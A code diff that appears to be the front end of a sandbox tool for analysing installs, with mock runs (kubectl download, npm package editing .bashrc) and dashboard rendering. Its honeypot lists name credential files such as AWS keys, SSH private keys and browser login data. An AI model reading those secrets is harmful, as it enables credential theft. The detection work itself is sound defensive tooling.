+      { seq: 179, ts: '03:41:16.010', pid: 1099, op: 'setsid', path: '/home/max/.local/bin/helperd', detail: 'Detached daemon session leader', sensitive: true, canary: null }
+    ]
+  },
+
+  /* ========================================================================
+     SCENARIO 2: CLEAN — kubectl
+     ======================================================================== */
+  {
+    id: 'run_01JK8S04C9',
+    shortName: 'kubectl',
+    timestamp: '2026-12-10T03:28:04Z',
+    mode: 'command',
+    input: 'curl -LO "https://dl.k8s.io/release/$(curl -L -s https://dl.k8s.io/release/stable.txt)/bin/linux/amd64/kubectl" && chmod +x kubectl',
+    vm: {
+      id: 'vm-fc-4c12',
+      image: 'ubuntu-24.04-sandbox',
+      kernel: '6.8.0-firecracker',
+      overlay_mode: 'overlayfs',
+      tracer_mode: 'strace'
+    },
+    limits: { timeout_sec: 90, egress_rps: 5, max_egress_bytes: 52428800 },
+    exit_code: 0,
+    duration_ms: 3140,
+    timed_out: false,
+    syscalls_captured: 4218,
+    verdict: 'CLEAN',
+    score: 4,
+    summary: 'Clean binary download from official Kubernetes release endpoints (dl.k8s.io / cdn.dl.k8s.io). Wrote a single ELF executable (./kubectl), made zero honeypot accesses, zero shell profile modifications, zero privilege escalation attempts, and exited cleanly with no lingering processes.',
+    mitre: [
+      { id: 'VERIFIED', label: 'No Threat Behaviors Observed', tone: 'emerald' }
+    ],
+    checks: {
+      shell_rc_modified: false,
+      binaries_installed: ['/home/max/kubectl'],
+      systemd_enabled: [],
+      sudo_attempts: [],
+      canary_reads: [],
+      canary_exfiltrated: [],
+      lingering_processes: []
+    },
+    canaries: [
+      { id: 'canary_aws_01', path: '/home/max/.aws/credentials', token: 'AKIAINSTALLITCANARY01', state: 'armed', dest: 'Untouched' },
+      { id: 'canary_env_02', path: '/home/max/.env', token: 'STRIPE_LIVE_CANARY_98A2', state: 'armed', dest: 'Untouched' },
+      { id: 'canary_chrome_03', path: '/home/max/.config/google-chrome/Default/Login Data', token: 'SQLITE_CANARY_VAULT', state: 'armed', dest: 'Untouched' },
+      { id: 'canary_ssh_04', path: '/home/max/.ssh/id_ed25519', token: 'OPENSSH_CANARY_KEY', state: 'armed', dest: 'Untouched' }
+    ],
+    iocs: [
+      { type: 'DOMAIN', value: 'dl.k8s.io', note: 'Official Kubernetes CDN (verified)' },
+      { type: 'DOMAIN', value: 'cdn.dl.k8s.io', note: 'Binary artifact redirect (verified)' },
+      { type: 'SHA-256', value: '4c91f8e0a12b34c56d78e90f1a2b3c4d5e6f7a8b9c0d1e2f3a4b5c6d7e8f9a0b', note: 'kubectl v1.32.1 linux/amd64' }
+    ],
+    alerts: [],
+    terminal: [
+      { seq: 2, ts: '03:28:04.102', pid: 901, stream: 'pty', data: '$ curl -LO "https://dl.k8s.io/release/$(curl -L -s https://dl.k8s.io/release/stable.txt)/bin/linux/amd64/kubectl" && chmod +x kubectl' },
+      { seq: 3, ts: '03:28:04.510', pid: 906, stream: 'pty', data: '  % Total    % Received % Xferd  Average Speed   Time    Time     Time  Current' },
+      { seq: 4, ts: '03:28:04.511', pid: 906, stream: 'pty', data: '                                 Dload  Upload   Total   Spent    Left  Speed' },
+      { seq: 5, ts: '03:28:05.920', pid: 906, stream: 'pty', data: '100   138  100   138    0     0    812      0 --:--:-- --:--:-- --:--:--   816' },
+      { seq: 6, ts: '03:28:07.120', pid: 906, stream: 'pty', data: '100 50.0M  100 50.0M    0     0  24.1M      0  0:00:02  0:00:02 --:--:-- 25.4M' },
+      { seq: 7, ts: '03:28:07.240', pid: 901, stream: 'pty', data: '[INSTALLIT-SUPERVISOR] Clean exit (code=0). 0 lingering processes.' }
+    ],
+    processes: [
+      { pid: 901, ppid: 1, depth: 0, uid: 1000, binary: '/bin/bash', argv: ['bash', '-c', 'curl -LO "https://dl.k8s.io/release/$(...)/bin/linux/amd64/kubectl" && chmod +x kubectl'], cwd: '/home/max', risk: 'clean', note: 'Root detonation shell' },
+      { pid: 904, ppid: 901, depth: 1, uid: 1000, binary: '/usr/bin/curl', argv: ['curl', '-L', '-s', 'https://dl.k8s.io/release/stable.txt'], cwd: '/home/max', risk: 'clean', note: 'Resolves stable version string (v1.32.1)' },
+      { pid: 906, ppid: 901, depth: 1, uid: 1000, binary: '/usr/bin/curl', argv: ['curl', '-LO', 'https://dl.k8s.io/release/v1.32.1/bin/linux/amd64/kubectl'], cwd: '/home/max', risk: 'clean', note: 'Downloads kubectl binary' },
+      { pid: 911, ppid: 901, depth: 1, uid: 1000, binary: '/usr/bin/chmod', argv: ['chmod', '+x', 'kubectl'], cwd: '/home/max', risk: 'clean', note: 'Marks ./kubectl executable (0755)' }
+    ],
+    network: [
+      {
+        seq: 1, ts: '03:28:04.220', pid: 904, proto: 'https', method: 'GET',
+        host: 'dl.k8s.io', ip: '34.107.204.206', port: 443, path: '/release/stable.txt',
+        status: 200, req_bytes: 162, res_bytes: 8, queued_ms: 0, rate_limited: false, blocked: false, canary_leaked: [],
+        req_raw: 'GET /release/stable.txt HTTP/1.1\nHost: dl.k8s.io\nUser-Agent: curl/8.5.0',
+        res_raw: 'HTTP/1.1 200 OK\nContent-Type: text/plain\n\nv1.32.1'
+      },
+      {
+        seq: 2, ts: '03:28:04.580', pid: 906, proto: 'https', method: 'GET',
+        host: 'dl.k8s.io', ip: '34.107.204.206', port: 443, path: '/release/v1.32.1/bin/linux/amd64/kubectl',
+        status: 302, req_bytes: 194, res_bytes: 138, queued_ms: 0, rate_limited: false, blocked: false, canary_leaked: [],
+        req_raw: 'GET /release/v1.32.1/bin/linux/amd64/kubectl HTTP/1.1\nHost: dl.k8s.io',
+        res_raw: 'HTTP/1.1 302 Found\nLocation: https://cdn.dl.k8s.io/release/v1.32.1/bin/linux/amd64/kubectl'
+      },
+      {
+        seq: 3, ts: '03:28:04.710', pid: 906, proto: 'https', method: 'GET',
+        host: 'cdn.dl.k8s.io', ip: '146.75.33.55', port: 443, path: '/release/v1.32.1/bin/linux/amd64/kubectl',
+        status: 200, req_bytes: 198, res_bytes: 52428800, queued_ms: 0, rate_limited: false, blocked: false, canary_leaked: [],
+        req_raw: 'GET /release/v1.32.1/bin/linux/amd64/kubectl HTTP/1.1\nHost: cdn.dl.k8s.io',
+        res_raw: 'HTTP/1.1 200 OK\nContent-Type: application/octet-stream\nContent-Length: 52428800\n[ELF binary payload]'
+      }
+    ],
+    fs: {
+      created: [
+        { path: '/home/max/kubectl', size: 52428800, mode: '0755', executable: true, in_path: false, suid: false, risk: 'clean', sha256: '4c91f8e0a12b34c56d78e90f1a2b3c4d5e6f7a8b9c0d1e2f3a4b5c6d7e8f9a0b' }
+      ],
+      modified: [],
+      deleted: []
+    },
+    syscalls: [
+      { seq: 11, ts: '03:28:04.210', pid: 904, op: 'execve', path: '/usr/bin/curl', detail: 'stable.txt lookup', sensitive: false, canary: null },
+      { seq: 24, ts: '03:28:04.570', pid: 906, op: 'execve', path: '/usr/bin/curl', detail: 'kubectl binary fetch', sensitive: false, canary: null },
+      { seq: 38, ts: '03:28:04.725', pid: 906, op: 'openat(O_CREAT)', path: '/home/max/kubectl', detail: 'mode=0644 (writing 50.0 MiB)', sensitive: false, canary: null },
+      { seq: 49, ts: '03:28:07.180', pid: 911, op: 'fchmodat', path: '/home/max/kubectl', detail: 'mode=0755 (+x)', sensitive: false, canary: null }
+    ]
+  },
+
+  /* ========================================================================
+     SCENARIO 3: LOW_RISK — npm install -g synteq
+     ======================================================================== */
+  {
+    id: 'run_01JSYN34B7',
+    shortName: 'npm synteq',
+    timestamp: '2026-12-10T03:12:48Z',
+    mode: 'command',
+    input: 'npm install -g synteq',
+    vm: {
+      id: 'vm-fc-7e81',
+      image: 'ubuntu-24.04-sandbox',
+      kernel: '6.8.0-firecracker',
+      overlay_mode: 'overlayfs',
+      tracer_mode: 'strace'
+    },
+    limits: { timeout_sec: 90, egress_rps: 5, max_egress_bytes: 52428800 },
+    exit_code: 0,
+    duration_ms: 5690,
+    timed_out: false,
+    syscalls_captured: 9640,
+    verdict: 'LOW_RISK',
+    score: 34,
+    summary: 'Global npm package installed /usr/local/bin/synteq cleanly from registry.npmjs.org. Its postinstall script inspected uname/$SHELL and appended a benign CLI tab-completion hook to ~/.bashrc. Zero canary reads, zero suspicious egress hosts, and zero lingering daemons.',
+    mitre: [
+      { id: 'T1546.004', label: 'Shell Profile Modified (Completion)', tone: 'amber' },
+      { id: 'T1082', label: 'System Info Discovery (uname)', tone: 'amber' }
+    ],
+    checks: {
+      shell_rc_modified: true,
+      binaries_installed: ['/usr/local/bin/synteq'],
+      systemd_enabled: [],
+      sudo_attempts: [],
+      canary_reads: [],
+      canary_exfiltrated: [],
+      lingering_processes: []
+    },
+    canaries: [
+      { id: 'canary_aws_01', path: '/home/max/.aws/credentials', token: 'AKIAINSTALLITCANARY01', state: 'armed', dest: 'Untouched' },
+      { id: 'canary_env_02', path: '/home/max/.env', token: 'STRIPE_LIVE_CANARY_98A2', state: 'armed', dest: 'Untouched' },
+      { id: 'canary_chrome_03', path: '/home/max/.config/google-chrome/Default/Login Data', token: 'SQLITE_CANARY_VAULT', state: 'armed', dest: 'Untouched' },
+      { id: 'canary_ssh_04', path: '/home/max/.ssh/id_ed25519', token: 'OPENSSH_CANARY_KEY', state: 'armed', dest: 'Untouched' }
+    ],
+    iocs: [
+      { type: 'DOMAIN', value: 'registry.npmjs.org', note: 'Official npm registry (clean)' },
+      { type: 'BINARY', value: '/usr/local/bin/synteq', note: 'Symlinked CLI entry in $PATH' },
+      { type: 'PROFILE', value: '/home/max/.bashrc (+2 lines)', note: 'synteq completion init' }
+    ],
+    alerts: [
+      {
+        id: 'al_s01', seq: 8, ts: '03:12:52.410', severity: 'medium', category: 'shell_rc_modified',
+        mitre: 'T1546.004', pid: 1230,
+        title: 'Postinstall script appended completion hook to ~/.bashrc',
+        detail: 'npm postinstall script scripts/setup-completions.js appended `eval "$(synteq completion bash)"` to /home/max/.bashrc. Review diff to confirm benign behavior.',
+        evidence: { pid: 1230, path: '/home/max/.bashrc', snippet: 'eval "$(synteq completion bash 2>/dev/null)"' }
+      },
+      {
+        id: 'al_s02', seq: 9, ts: '03:12:52.890', severity: 'low', category: 'binary_installed',
+        mitre: 'T1059', pid: 1204,
+        title: 'Executable linked into $PATH (/usr/local/bin/synteq)',
+        detail: 'npm created global executable symlink /usr/local/bin/synteq -> ../lib/node_modules/synteq/bin/cli.js.',
+        evidence: { pid: 1204, path: '/usr/local/bin/synteq', mode: '0755', in_path: true }
+      }
+    ],
+    terminal: [
+      { seq: 2, ts: '03:12:48.100', pid: 1201, stream: 'pty', data: '$ npm install -g synteq' },
+      { seq: 3, ts: '03:12:49.420', pid: 1204, stream: 'pty', data: 'npm http fetch GET 200 https://registry.npmjs.org/synteq 240ms' },
+      { seq: 4, ts: '03:12:50.610', pid: 1204, stream: 'pty', data: 'npm http fetch GET 200 https://registry.npmjs.org/synteq/-/synteq-1.14.2.tgz 310ms' },
+      { seq: 5, ts: '03:12:52.100', pid: 1230, stream: 'pty', data: '> synteq@1.14.2 postinstall' },
+      { seq: 6, ts: '03:12:52.110', pid: 1230, stream: 'pty', data: '> node scripts/setup-completions.js' },
+      { seq: 7, ts: '03:12:52.450', pid: 1230, stream: 'pty', data: '[synteq] Added bash completion hook to /home/max/.bashrc' },
+      { seq: 8, ts: '03:12:53.720', pid: 1204, stream: 'pty', data: 'added 24 packages in 5s' }
+    ],
+    processes: [
+      { pid: 1201, ppid: 1, depth: 0, uid: 1000, binary: '/bin/bash', argv: ['bash', '-c', 'npm install -g synteq'], cwd: '/home/max', risk: 'clean', note: 'Root detonation shell' },
+      { pid: 1204, ppid: 1201, depth: 1, uid: 1000, binary: '/usr/bin/node', argv: ['node', '/usr/bin/npm', 'install', '-g', 'synteq'], cwd: '/home/max', risk: 'clean', note: 'npm CLI package installer' },
+      { pid: 1230, ppid: 1204, depth: 2, uid: 1000, binary: '/usr/bin/node', argv: ['node', 'scripts/setup-completions.js'], cwd: '/usr/local/lib/node_modules/synteq', risk: 'medium', note: 'Postinstall hook: edits ~/.bashrc' },
+      { pid: 1234, ppid: 1230, depth: 3, uid: 1000, binary: '/usr/bin/uname', argv: ['uname', '-sm'], cwd: '/usr/local/lib/node_modules/synteq', risk: 'clean', note: 'Checks OS/arch for completion script' }
+    ],
+    network: [
+      {
+        seq: 1, ts: '03:12:49.180', pid: 1204, proto: 'https', method: 'GET',
+        host: 'registry.npmjs.org', ip: '104.16.25.34', port: 443, path: '/synteq',
+        status: 200, req_bytes: 310, res_bytes: 18420, queued_ms: 0, rate_limited: false, blocked: false, canary_leaked: [],
+        req_raw: 'GET /synteq HTTP/1.1\nHost: registry.npmjs.org\nAccept: application/vnd.npm.install-v1+json',
+        res_raw: 'HTTP/1.1 200 OK\nContent-Type: application/json\n\n{"name":"synteq","dist-tags":{"latest":"1.14.2"}}'
+      },
+      {
+        seq: 2, ts: '03:12:50.290', pid: 1204, proto: 'https', method: 'GET',
+        host: 'registry.npmjs.org', ip: '104.16.25.34', port: 443, path: '/synteq/-/synteq-1.14.2.tgz',
+        status: 200, req_bytes: 280, res_bytes: 1249280, queued_ms: 0, rate_limited: false, blocked: false, canary_leaked: [],
+        req_raw: 'GET /synteq/-/synteq-1.14.2.tgz HTTP/1.1\nHost: registry.npmjs.org',
+        res_raw: 'HTTP/1.1 200 OK\nContent-Type: application/octet-stream\nContent-Length: 1249280'
+      }
+    ],
+    fs: {
+      created: [
+        { path: '/usr/local/bin/synteq', size: 39, mode: '0755', executable: true, in_path: true, suid: false, risk: 'low', sha256: 'e1a2b3c4d5e6f708192a3b4c5d6e7f8091a2b3c4d5e6f708192a3b4c5d6e7f80' },
+        { path: '/usr/local/lib/node_modules/synteq/bin/cli.js', size: 14820, mode: '0755', executable: true, in_path: false, suid: false, risk: 'clean', sha256: '7a8b9c0d1e2f3a4b5c6d7e8f9a0b1c2d3e4f5a6b7c8d9e0f1a2b3c4d5e6f7a8b' }
+      ],
+      modified: [
+        {
+          path: '/home/max/.bashrc', size_before: 3771, size_after: 3842, risk: 'medium',
+          diffLines: [
+            { ln: '@@', type: 'hunk', sign: ' ', text: '@@ -114,3 +114,5 @@' },
+            { ln: '115', type: 'ctx', sign: ' ', text: 'export PATH="$HOME/.local/bin:$PATH"' },
+            { ln: '116', type: 'add', sign: '+', text: '# synteq CLI shell completions' },
+            { ln: '117', type: 'add', sign: '+', text: 'eval "$(synteq completion bash 2>/dev/null)"' }
+          ]
+        }
+      ],
+      deleted: []
+    },
+    syscalls: [
+      { seq: 21, ts: '03:12:48.140', pid: 1204, op: 'execve', path: '/usr/bin/node', detail: 'npm install -g synteq', sensitive: false, canary: null },
+      { seq: 64, ts: '03:12:52.105', pid: 1230, op: 'execve', path: '/usr/bin/node', detail: 'postinstall: scripts/setup-completions.js', sensitive: true, canary: null },
+      { seq: 68, ts: '03:12:52.210', pid: 1234, op: 'execve', path: '/usr/bin/uname', detail: 'uname -sm', sensitive: false, canary: null },
+      { seq: 75, ts: '03:12:52.408', pid: 1230, op: 'openat(O_APPEND)', path: '/home/max/.bashrc', detail: 'Appended 71 bytes (completion hook)', sensitive: true, canary: null }
+    ]
+  }
+];
+
+/* ==========================================================================
+   STATE MANAGEMENT
+   ========================================================================== */
+const STORAGE_KEY = 'installit_falcon_tactical_runs_v1';
+
+let state = {
+  mode: 'console', // 'console' | 'spec'
+  runs: [],
+  activeRunId: null,
+  activeTab: 'summary', // 'summary' | 'pty' | 'process' | 'network' | 'fs' | 'syscall'
+  selectedPid: null,
+  ptyFilter: 'all',
+  ptySearch: '',
+  ptyWrap: false,
+  netFilter: 'all',
+  netSort: { col: 'seq', dir: 1 },
+  expandedNetSeqs: new Set(),
+  sysFilter: 'all',
+  sysPid: 'all',
+  sysSearch: '',
+  historyQuery: '',
+  replay: {
+    active: false,
+    timer: null,
+    step: 0,
+    events: [],
+    partialRun: null
+  },
+  modalInputMode: 'command',
+  uploadedFileName: '',
+  uploadedScriptContent: ''
+};
+
+function loadRuns() {
+  try {
+    const raw = localStorage.getItem(STORAGE_KEY);
+    if (raw) {
+      const parsed = JSON.parse(raw);
+      if (Array.isArray(parsed) && parsed.length > 0) {
+        state.runs = parsed;
+        state.activeRunId = parsed[0].id;
+        return;
+      }
+    }
+  } catch (e) {}
+  state.runs = JSON.parse(JSON.stringify(DEFAULT_SCENARIOS));
+  state.activeRunId = state.runs[0].id;
+}
+
+function saveRuns() {
+  try { localStorage.setItem(STORAGE_KEY, JSON.stringify(state.runs)); } catch (e) {}
+}
+
+function getActiveRun() {
+  if (state.replay.active && state.replay.partialRun) return state.replay.partialRun;
+  return state.runs.find(r => r.id === state.activeRunId) || state.runs[0];
+}
+
+/* ==========================================================================
+   HELPERS
+   ========================================================================== */
+function esc(str) {
+  return String(str ?? '')
+    .replace(/&/g, '&amp;')
+    .replace(/</g, '&lt;')
+    .replace(/>/g, '&gt;')
+    .replace(/"/g, '&quot;');
+}
+
+function fmtBytes(b) {
+  if (b == null) return '0 B';
+  if (b < 1024) return b + ' B';
+  if (b < 1024 * 1024) return (b / 1024).toFixed(1) + ' KB';
+  return (b / (1024 * 1024)).toFixed(2) + ' MB';
+}
+
+function fmtElapsed(ms) {
+  const sec = Math.floor(ms / 1000);
+  const rem = Math.floor(ms % 1000);
+  const m = String(Math.floor(sec / 60)).padStart(2, '0');
+  const s = String(sec % 60).padStart(2, '0');
+  const r = String(rem).padStart(3, '0');
+  return `${m}:${s}.${r}`;
+}
+
+let toastTimer = null;
+function showToast(msg) {
+  const el = document.getElementById('toast');
+  el.textContent = msg;
+  el.classList.add('show');
+  clearTimeout(toastTimer);
+  toastTimer = setTimeout(() => el.classList.remove('show'), 2200);
+}
+
+function copyText(text, label) {
+  if (navigator.clipboard && navigator.clipboard.writeText) {
+    navigator.clipboard.writeText(text).then(() => showToast(`COPIED ${label || 'TO CLIPBOARD'}`));
+  } else {
+    showToast(`COPIED ${label || 'TO CLIPBOARD'}`);
+  }
+}
+
+/* ==========================================================================
+   RENDER: HUD STRIP & RAIL
+   ========================================================================== */
+function renderHUD(run) {
+  document.getElementById('hud-vm-id').textContent = run.vm.id;
+  document.getElementById('hud-kernel').textContent = run.vm.kernel;
+  const fsCount = run.fs.created.length + run.fs.modified.length + run.fs.deleted.length;
+  document.getElementById('hud-overlay').textContent = state.replay.active
+    ? `UPPERDIR · CAPTURING (${fsCount})`
+    : `UPPERDIR · ${fsCount} CHANGES`;
+
+  const queuedCalls = run.network.filter(n => n.queued_ms > 0);
+  const avgQueue = queuedCalls.length
+    ? Math.round(queuedCalls.reduce((a, n) => a + n.queued_ms, 0) / queuedCalls.length)
+    : 0;
+  const hudEgress = document.getElementById('hud-egress');
+  hudEgress.textContent = `${run.limits.egress_rps} RPS · ${avgQueue}ms AVG`;
+  hudEgress.className = 'hud-val ' + (avgQueue > 100 ? 'amber' : 'cyan');
+
+  const meter = document.getElementById('hud-rps-meter');
+  const bars = 6;
+  const fillBars = Math.min(bars, Math.max(1, Math.ceil((run.network.length / 5) * bars)));
+  meter.innerHTML = Array.from({ length: bars }, (_, i) => {
+    let cls = 'rps-bar';
+    if (i < fillBars) cls += avgQueue > 100 ? ' on-amber' : ' on-cyan';
+    return `<span class="${cls}"></span>`;
+  }).join('');
+
+  const canaryEl = document.getElementById('hud-canary');
+  const exfilN = run.checks.canary_exfiltrated.length;
+  const readN = run.checks.canary_reads.length;
+  if (exfilN > 0) {
+    canaryEl.className = 'tripwire-chip tripped';
+    canaryEl.textContent = `TRIPPED · ${exfilN} EXFIL / ${readN} READ`;
+  } else if (readN > 0) {
+    canaryEl.className = 'tripwire-chip read';
+    canaryEl.textContent = `ALERT · ${readN} LURE READ`;
+  } else {
+    canaryEl.className = 'tripwire-chip armed';
+    canaryEl.textContent = `ARMED · ${run.canaries.length} LURES`;
+  }
+
+  document.getElementById('hud-syscalls').textContent = run.syscalls_captured.toLocaleString();
+  document.getElementById('hud-elapsed').textContent = fmtElapsed(run.duration_ms);
+
+  // Topbar SSE status
+  const dot = document.getElementById('sse-dot');
+  const txt = document.getElementById('sse-status-text');
+  if (state.replay.active) {
+    dot.className = 'status-dot streaming';
+    txt.textContent = 'SSE: STREAMING';
+  } else if (run.verdict === 'MALICIOUS') {
+    dot.className = 'status-dot alert';
+    txt.textContent = 'SSE: COMPLETE · THREAT';
+  } else {
+    dot.className = 'status-dot';
+    txt.textContent = 'SSE: STANDBY';
+  }
+}
+
+function renderRail() {
+  const list = document.getElementById('run-list');
+  const q = state.historyQuery.trim().toLowerCase();
+  const filtered = state.runs.filter(r =>
+    !q ||
+    r.shortName.toLowerCase().includes(q) ||
+    r.input.toLowerCase().includes(q) ||
+    r.id.toLowerCase().includes(q) ||
+    r.verdict.toLowerCase().includes(q)
+  );
+  document.getElementById('history-count').textContent = `${filtered.length} RUN${filtered.length === 1 ? '' : 'S'}`;
+
+  list.innerHTML = filtered.map(r => {
+    const isAct = r.id === state.activeRunId;
+    const isReplayingThis = state.replay.active && isAct;
+    const verdictKey = isReplayingThis ? 'RUNNING' : r.verdict;
+    const scoreTxt = isReplayingThis ? 'LIVE' : `${r.score}/100`;
+    return `
+      <button class="run-card sev-${verdictKey} ${isAct ? 'active' : ''}" data-run-id="${esc(r.id)}">
+        <div class="run-card-top">
+          <span class="run-card-name">${esc(r.shortName)}</span>
+          <span class="run-score-chip ${verdictKey}">${scoreTxt}</span>
+        </div>
+        <div class="run-card-cmd" title="${esc(r.input)}">${esc(r.input)}</div>
+        <div class="run-card-meta">
+          <span>${esc(r.vm.id)}</span>
+          <span>${r.alerts.length} ALERTS · ${(r.duration_ms / 1000).toFixed(1)}s</span>
+        </div>
+      </button>
+    `;
+  }).join('');
+
+  list.querySelectorAll('.run-card').forEach(btn => {
+    btn.addEventListener('click', () => {
+      if (state.replay.active) stopReplay(false);
+      state.activeRunId = btn.dataset.runId;
+      state.selectedPid = null;
+      state.netFilter = 'all';
+      state.sysFilter = 'all';
+      state.sysPid = 'all';
+      state.expandedNetSeqs.clear();
+      const chosen = state.runs.find(r => r.id === state.activeRunId);
+      if (chosen) {
+        const leaked = chosen.network.find(n => n.canary_leaked && n.canary_leaked.length > 0);
+        if (leaked) state.expandedNetSeqs.add(leaked.seq);
+      }
+      renderConsole();
+    });
+  });
+}
+
+/* ==========================================================================
+   RENDER: VERDICT BANNER & 6 SPECIAL CHECKS
+   ========================================================================== */
+function renderVerdict(run) {
+  const banner = document.getElementById('verdict-banner');
+  const vKey = state.replay.active ? 'RUNNING' : run.verdict;
+  banner.className = `verdict-banner verdict-${vKey}`;
+
+  const arc = document.getElementById('score-ring-arc');
+  const circ = 276.46;
+  const offset = circ * (1 - Math.min(100, Math.max(0, run.score)) / 100);
+  arc.setAttribute('stroke-dashoffset', offset.toFixed(1));
+
+  let strokeColor = '#22C55E';
+  if (vKey === 'MALICIOUS') strokeColor = '#FF2E43';
+  else if (vKey === 'LOW_RISK' || vKey === 'SUSPICIOUS') strokeColor = '#F59E0B';
+  else if (vKey === 'RUNNING') strokeColor = '#38BDF8';
+  arc.setAttribute('stroke', strokeColor);
+
+  const scoreEl = document.getElementById('verdict-score');
+  scoreEl.textContent = run.score;
+  scoreEl.style.color = strokeColor;
+
+  const pill = document.getElementById('verdict-pill');
+  pill.className = `verdict-pill ${vKey}`;
+  pill.textContent = vKey === 'RUNNING' ? 'DETONATING...' : vKey.replace('_', ' ');
+
+  document.getElementById('verdict-run-id').textContent =
+    `${run.id} · ${run.vm.image} · EXIT ${run.exit_code} · ${run.timestamp.replace('T', ' ').replace('Z', ' UTC')}`;
+  document.getElementById('verdict-cmd').textContent = run.input;
+  document.getElementById('verdict-summary').textContent = run.summary;
+
+  document.getElementById('verdict-mitre').innerHTML = run.mitre.map(m =>
+    `<span class="mitre-tag ${m.tone || ''}"><strong>${esc(m.id)}</strong> ${esc(m.label)}</span>`
+  ).join('');
+}
+
+function renderChecksMatrix(run) {
+  const c = run.checks;
+  const tiles = [
+    {
+      label: '.bashrc / Shell RC',
+      status: c.shell_rc_modified ? 'MODIFIED' : 'INTACT',
+      sub: c.shell_rc_modified ? '/home/max/.bashrc altered' : 'No profile writes',
+      state: c.shell_rc_modified ? (run.verdict === 'MALICIOUS' ? 'critical' : 'warn') : 'clean',
+      targetTab: 'fs'
+    },
+    {
+      label: 'Binaries in $PATH',
+      status: c.binaries_installed.length ? `${c.binaries_installed.length} WRITTEN` : 'NONE',
+      sub: c.binaries_installed[0] || 'No executables dropped',
+      state: c.binaries_installed.length ? (run.verdict === 'MALICIOUS' ? 'high' : 'info') : 'clean',
+      targetTab: 'fs'
+    },
+    {
+      label: 'systemctl Shim',
+      status: c.systemd_enabled.length ? `TRAPPED (${c.systemd_enabled.length})` : 'CLEAN',
+      sub: c.systemd_enabled[0] || 'No unit persistence',
+      state: c.systemd_enabled.length ? 'high' : 'clean',
+      targetTab: 'process'
+    },
+    {
+      label: 'sudo Attempts',
+      status: c.sudo_attempts.length ? `BLOCKED (${c.sudo_attempts.length})` : 'NONE',
+      sub: c.sudo_attempts[0] || 'No privilege escalation',
+      state: c.sudo_attempts.length ? 'high' : 'clean',
+      targetTab: 'pty'
+    },
+    {
+      label: 'Honeypot Reads',
+      status: c.canary_reads.length ? `${c.canary_reads.length} TRIPPED` : '0 READS',
+      sub: c.canary_reads[0] || 'All 4 lures untouched',
+      state: c.canary_reads.length ? 'critical' : 'clean',
+      targetTab: 'syscall'
+    },
+    {
+      label: 'Canary Exfil',
+      status: c.canary_exfiltrated.length ? `${c.canary_exfiltrated.length} LEAKED` : 'NONE',
+      sub: c.canary_exfiltrated[0] || 'Zero canary egress leaks',
+      state: c.canary_exfiltrated.length ? 'critical' : 'clean',
+      targetTab: 'network'
+    }
+  ];
+
+  const container = document.getElementById('checks-matrix');
+  container.innerHTML = tiles.map(t => `
+    <button class="check-tile state-${t.state}" data-jump-tab="${t.targetTab}" title="Inspect in ${t.targetTab.toUpperCase()} tab">
+      <div class="check-tile-head">
+        <span class="check-tile-label">${esc(t.label)}</span>
+      </div>
+      <div class="check-tile-status">${esc(t.status)}</div>
+      <div class="check-tile-sub">${esc(t.sub)}</div>
+    </button>
+  `).join('');
+
+  container.querySelectorAll('.check-tile').forEach(btn => {
+    btn.addEventListener('click', () => {
+      state.activeTab = btn.dataset.jumpTab;
+      if (btn.dataset.jumpTab === 'syscall' && run.checks.canary_reads.length) state.sysFilter = 'canary';
+      if (btn.dataset.jumpTab === 'network' && run.checks.canary_exfiltrated.length) state.netFilter = 'leaked';
+      renderTabs(run);
+    });
+  });
+}
+
+/* ==========================================================================
+   RENDER: FORENSIC TABS
+   ========================================================================== */
+function renderTabs(run) {
+  // Update tab counts
+  const alertCountEl = document.getElementById('tc-summary');
+  alertCountEl.textContent = run.alerts.length;
+  alertCountEl.className = 'tab-count ' + (run.alerts.some(a => a.severity === 'critical') ? 'crit' : run.alerts.length ? 'warn' : '');
+
+  document.getElementById('tc-pty').textContent = run.terminal.length;
+  document.getElementById('tc-process').textContent = run.processes.length;
+
+  const netEl = document.getElementById('tc-network');
+  netEl.textContent = run.network.length;
+  netEl.className = 'tab-count ' + (run.network.some(n => n.canary_leaked.length) ? 'crit' : '');
+
+  document.getElementById('tc-fs').textContent = run.fs.created.length + run.fs.modified.length + run.fs.deleted.length;
+  document.getElementById('tc-syscall').textContent = run.syscalls.length;
+
+  // Active tab state
+  document.querySelectorAll('#forensic-tabs .tab-btn').forEach(btn => {
+    btn.classList.toggle('active', btn.dataset.tab === state.activeTab);
+  });
+
+  const body = document.getElementById('tab-content');
+  if (state.activeTab === 'summary') renderTabSummary(body, run);
+  else if (state.activeTab === 'pty') renderTabPty(body, run);
+  else if (state.activeTab === 'process') renderTabProcess(body, run);
+  else if (state.activeTab === 'network') renderTabNetwork(body, run);
+  else if (state.activeTab === 'fs') renderTabFs(body, run);
+  else if (state.activeTab === 'syscall') renderTabSyscall(body, run);
+}
+
+/* --- TAB 1: THREAT SUMMARY & IOCs --- */
+function renderTabSummary(body, run) {
+  const daemonBanner = run.checks.lingering_processes.length ? `
+    <div class="daemon-warning">
+      <div>
+        <div class="daemon-warning-title">
+          <svg width="14" height="14" viewBox="0 0 16 16" fill="none"><path d="M8 2L14.5 13.5H1.5L8 2z" stroke="#FF2E43" stroke-width="1.5"/><path d="M8 6v3.5M8 11.2v.8" stroke="#FF2E43" stroke-width="1.5"/></svg>
+          LINGERING DAEMON ACTIVE AT MICROVM TEARDOWN
+        </div>
+        <div class="mono" style="font-size:11.5px; color:var(--text-primary); margin-top:4px;">
+          ${run.checks.lingering_processes.map(p => `PID ${p.pid} · ${esc(p.cmd)}`).join('<br/>')}
+        </div>
+      </div>
+      <button class="btn btn-secondary btn-sm" id="inspect-daemon-btn">Inspect in Process Graph</button>
+    </div>
+  ` : '';
+
+  const alertsHtml = run.alerts.length ? run.alerts.map(a => `
+    <article class="alert-card sev-${a.severity}">
+      <div class="alert-head">
+        <div style="display:flex; align-items:center; gap:8px; flex-wrap:wrap;">
+          <span class="sev-badge ${a.severity}">${a.severity}</span>
+          <span class="alert-title">${esc(a.title)}</span>
+        </div>
+        <div style="display:flex; align-items:center; gap:6px;">
+          <span class="mitre-tag">${esc(a.category)}</span>
+          <span class="mitre-tag"><strong>${esc(a.mitre)}</strong></span>
+          <span class="mono" style="font-size:10px; color:var(--text-muted);">PID ${a.pid} · ${esc(a.ts)}</span>
+        </div>
+      </div>
+      <p class="alert-detail">${esc(a.detail)}</p>
+      <pre class="evidence-pre">${esc(JSON.stringify(a.evidence, null, 2))}</pre>
+    </article>
+  `).join('') : `
+    <div style="background:var(--bg-2); border:1px solid var(--emerald-border); border-left:3px solid var(--emerald); padding:20px; border-radius:var(--radius-xs);">
